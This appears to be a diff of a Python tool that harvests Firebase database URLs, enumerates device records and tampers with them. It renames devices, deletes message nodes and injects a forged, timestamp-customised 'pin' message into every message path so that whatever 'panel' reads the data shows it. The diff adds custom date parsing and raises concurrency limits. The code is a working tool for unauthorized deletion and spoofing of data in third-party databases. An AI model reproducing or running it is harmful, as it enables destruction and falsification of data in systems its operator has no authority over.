@@ -4,12 +4,14 @@ import random
 import re
 import time
 import zipfile
-from datetime import datetime, timezone
+from datetime import datetime, timezone, timedelta
 from typing import Optional
 
 import httpx
 
 from config import DEVICE_PATHS, MESSAGE_PATHS, MAX_DEVICE_CONCURRENCY, HTTP_TIMEOUT
+
+IST = timezone(timedelta(hours=5, minutes=30))
 
 URL_REGEX = re.compile(
     r"https?://[a-zA-Z0-9_-]+\.(?:firebaseio\.com|firebasedatabase\.app)(?:/[^\s\"'<>]*)?",
@@ -115,17 +117,50 @@ def make_push_key() -> str:
     return "-M" + "".join(random.choice(chars) for _ in range(18))
 
 
-def make_pin_payload(sender: str, body: str) -> dict:
-    now_ms = int(time.time() * 1000)
-    future_minutes = random.randint(24 * 60, 47 * 60)
-    pin_ts = now_ms + (future_minutes * 60 * 1000)
+def ist_now_str() -> str:
+    return datetime.now(IST).strftime("%d-%m-%Y %I:%M:%S %p [IST]")
 
-    d = datetime.fromtimestamp(pin_ts / 1000, tz=timezone.utc)
+
+def _parse_custom_date(date_str: str | None):
+    """Parse user-provided date like '29-12-2026', '29-12-2026 06:30 am', '2026-12-29 06:30'. Returns epoch ms or None."""
+    if not date_str:
+        return None
+    s = date_str.strip()
+    formats = [
+        "%d-%m-%Y %I:%M %p",
+        "%d-%m-%Y %H:%M",
+        "%d-%m-%Y",
+        "%Y-%m-%d %I:%M %p",
+        "%Y-%m-%d %H:%M",
+        "%Y-%m-%d",
+        "%d/%m/%Y %I:%M %p",
+        "%d/%m/%Y %H:%M",
+        "%d/%m/%Y",
+    ]
+    for fmt in formats:
+        try:
+            dt = datetime.strptime(s, fmt).replace(tzinfo=IST)
+            return int(dt.timestamp() * 1000)
+        except Exception:
+            continue
+    return None
+
+
+def make_pin_payload(sender: str, body: str, custom_date: str | None = None) -> dict:
+    custom_ms = _parse_custom_date(custom_date)
+    if custom_ms:
+        pin_ts = custom_ms
+    else:
+        now_ms = int(time.time() * 1000)
+        future_minutes = random.randint(24 * 60, 47 * 60)
+        pin_ts = now_ms + (future_minutes * 60 * 1000)
+
+    d = datetime.fromtimestamp(pin_ts / 1000, tz=IST)
     hh = d.hour % 12 or 12
-    ampm = "pm" if d.hour >= 12 else "am"
+    ampm = "am" if d.hour < 12 else "pm"
     date_str = f"{_pad(d.day)}-{_pad(d.month)}-{d.year} | {_pad(hh)}:{_pad(d.minute)}:{_pad(d.second)} {ampm}"
     date_str2 = f"{d.year}-{_pad(d.month)}-{_pad(d.day)} {_pad(d.hour)}:{_pad(d.minute)}:{_pad(d.second)}"
-    iso = d.isoformat().replace("+00:00", "Z")
+    iso = datetime.fromtimestamp(pin_ts / 1000, tz=timezone.utc).isoformat().replace("+00:00", "Z")
 
     return {
         "message": body, "body": body, "text": body, "msg": body,
@@ -227,7 +262,7 @@ class FirebaseClient:
     def __init__(self):
         self._client = httpx.AsyncClient(
             timeout=HTTP_TIMEOUT,
-            limits=httpx.Limits(max_connections=150, max_keepalive_connections=60),
+            limits=httpx.Limits(max_connections=250, max_keepalive_connections=100),
         )
 
     async def close(self):
@@ -326,10 +361,8 @@ class FirebaseClient:
             for nested in ("info", "deviceInfo", "metadata", "details", "system"):
                 if isinstance(scrubbed.get(nested), dict):
                     for k in forced_top:
-                        if k in scrubbed[nested] or True:
-                            scrubbed[nested][k] = new_name
+                        scrubbed[nested][k] = new_name
 
-            # Wipe nested message containers — only our single pin
             key_inline = make_push_key()
             for field in DEVICE_MSG_FIELDS:
                 scrubbed[field] = {key_inline: payload}
@@ -343,23 +376,20 @@ class FirebaseClient:
             await self.put_json(dev_url, scrubbed)
 
         key = make_push_key()
-        # Wipe top-level message nodes
         for mpath in TOP_MSG_PATHS:
             await self.delete(f"{db_url}/{mpath}/{dev_id}.json{q}")
 
-        # Inject pin in every message path so whichever the panel reads, it sees ours
         for mpath in ["sms", "messages", "inbox", "receivedMessages", "notifications"]:
             await self.put_json(f"{db_url}/{mpath}/{dev_id}/{key}.json{q}", payload)
 
         return True
 
-    async def process_db(self, db_url: str, auth: Optional[str], payload: dict, new_name: str, max_devices: int = 80):
+    async def process_db(self, db_url: str, auth: Optional[str], payload: dict, new_name: str, max_devices: int = 60):
         disc = await self.discover_devices(db_url, auth)
         if not disc:
             return {"ok": False, "devices": 0, "success": 0, "stats": None}
 
         stats = await self.fetch_stats(db_url, auth, disc)
-
         all_devs = []
         for entry in disc:
             for dev_id in entry["ids"]:
